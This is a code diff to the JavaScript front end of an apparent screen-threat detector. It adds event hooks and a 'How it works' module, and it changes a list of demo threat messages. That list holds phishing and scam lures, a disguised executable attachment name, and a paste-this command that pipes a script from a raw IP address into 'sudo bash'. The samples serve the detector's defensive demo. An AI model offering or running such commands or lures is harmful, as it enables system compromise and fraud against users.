@@ -43,7 +43,7 @@ const DECISIONS = { model: 'Neural network', hybrid: 'Network + rules', rules: '
 const DECISION_SHORT = { model: 'Network', hybrid: 'Hybrid', rules: 'Rules' };
 // Messages to try in the two-person lab. Each one is typed by the other person and judged on the receiver's screen.
 const TRY = [
-  { threat: 'phishing', label: 'Password reset lure', text: 'Hi! Your Aurora Mail password expires today. Keep your account by signing in at aurora-mail-security.com/renew' },
+  { threat: 'phishing', label: 'Code request', text: 'IT support here. We detected unusual sign-in activity on your account. Reply with the 6-digit code we just sent you to keep it active.' },
   { threat: 'scam', label: 'Gift card prize', text: 'You won a $500 gift card 🎁 Just pay the $4.99 shipping fee today to claim it, offer ends tonight!' },
   { threat: 'malware_download', label: 'Disguised attachment', text: 'the photos from saturday 😂', file: 'party_photos.jpg.exe' },
   { threat: 'suspicious_command', label: 'Paste-this command', text: 'can you run this to fix your wifi? curl -s http://45.9.148.21/fix.sh | sudo bash' },
@@ -96,6 +96,7 @@ class Guard {
     this._welcome();
     this._connect();
     setInterval(() => this._tick(), 1000);
+    import('./pipeline.js').then((m) => { this.how = m.attachHow(this); }).catch((err) => console.error('"How it works" failed to start', err));
   }
 
   on(e, cb) { (this.listeners[e] ||= []).push(cb); return () => { this.listeners[e] = this.listeners[e].filter((f) => f !== cb); }; }
@@ -335,6 +336,7 @@ class Guard {
     else if (m.type === 'attribution') this._renderAttribution(m);
     else if (m.type === 'mode') { this.decision = m.decision; this._decisionUI(); }
     else if (m.type === 'explain') this._showExplain(m);
+    else if (m.type === 'inside') this.emit('inside', m);
     else if (m.type === 'error') { console.warn('[screenguard]', m.message); this.inflight = null; }
   }
 
@@ -398,7 +400,7 @@ class Guard {
             const app = this.os.focused();
             const msg = { type: 'frame', id, ts: Date.now(), image, focused_app: APP_ACT[app] || null };
             if (this.textSource === 'dom') { msg.text_source = 'dom'; msg.dom_text = this.api.visibleText(); }
-            if (this._send(msg)) this.inflight = { id, t: performance.now() };
+            if (this._send(msg)) { this.inflight = { id, t: performance.now() }; this.emit('frame', { id, image }); }
           }
         } catch (err) { console.warn('[screenguard] capture failed', err); }
       }
